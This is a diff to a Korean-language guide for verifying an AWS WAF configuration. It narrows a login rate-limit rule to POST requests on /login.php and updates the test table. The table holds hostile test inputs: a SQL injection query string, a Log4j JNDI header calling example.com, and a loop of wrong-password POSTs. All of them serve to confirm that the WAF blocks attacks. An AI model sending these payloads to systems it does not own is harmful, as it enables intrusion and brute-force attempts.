@@ -8,7 +8,7 @@
 |---|---|
 | Web ACL | `cnb-web-acl`, 범위 `REGIONAL`, 기본 동작 allow |
 | 관리형 룰 그룹 | `AWSManagedRulesCommonRuleSet`(10), `AWSManagedRulesSQLiRuleSet`(20), `AWSManagedRulesKnownBadInputsRuleSet`(30) |
-| 속도 기반 룰 | `login-rate-limit`(40): 경로에 `login`이 들어간 요청을 같은 IP 기준 60초에 10회 넘게 보내면 차단 |
+| 속도 기반 룰 | `login-rate-limit`(40): 경로가 `/login.php`로 끝나는 POST 요청(로그인 시도)을 같은 IP 기준 60초에 10회 넘게 보내면 차단 |
 | 차단 응답 | 기본 403 |
 | 로그 | CloudWatch 로그 그룹 `aws-waf-logs-cnb`(3.2) |
 
@@ -77,10 +77,10 @@ ALB_DNS=$(aws elbv2 describe-load-balancers --load-balancer-arns "$ALB_ARN" --qu
 | 정상 요청 | `curl -s -o /dev/null -w "%{http_code}\n" "http://$ALB_DNS/"` | 200 또는 302 | - |
 | SQL 인젝션 | `curl -s -o /dev/null -w "%{http_code}\n" "http://$ALB_DNS/?id=1%27%20OR%20%271%27=%271"` | 403 | `AWSManagedRulesSQLiRuleSet` |
 | Log4j 입력 | `curl -s -o /dev/null -w "%{http_code}\n" -H 'X-Api-Version: ${jndi:ldap://example.com/a}' "http://$ALB_DNS/"` | 403 | `AWSManagedRulesKnownBadInputsRuleSet` |
-| 로그인 속도 제한 | 아래 반복 명령 | 앞쪽은 200, 이후 403 | `login-rate-limit` |
+| 로그인 속도 제한 | 아래 반복 명령 | 앞쪽은 200 또는 302, 이후 403 | `login-rate-limit` |
 
 ```bash
-for i in $(seq 1 30); do curl -s -o /dev/null -w "%{http_code} " "http://$ALB_DNS/login.php"; sleep 1; done; echo
+for i in $(seq 1 30); do curl -s -o /dev/null -w "%{http_code} " -X POST -d "username=admin&password=wrong$i&Login=Login" "http://$ALB_DNS/login.php"; sleep 1; done; echo
 ```
 
 속도 기반 룰은 집계에 수십 초 지연이 있어 11번째 요청에서 바로 막히지 않을 수 있다. 403이 나오기 시작하는 시점을 기록한다.
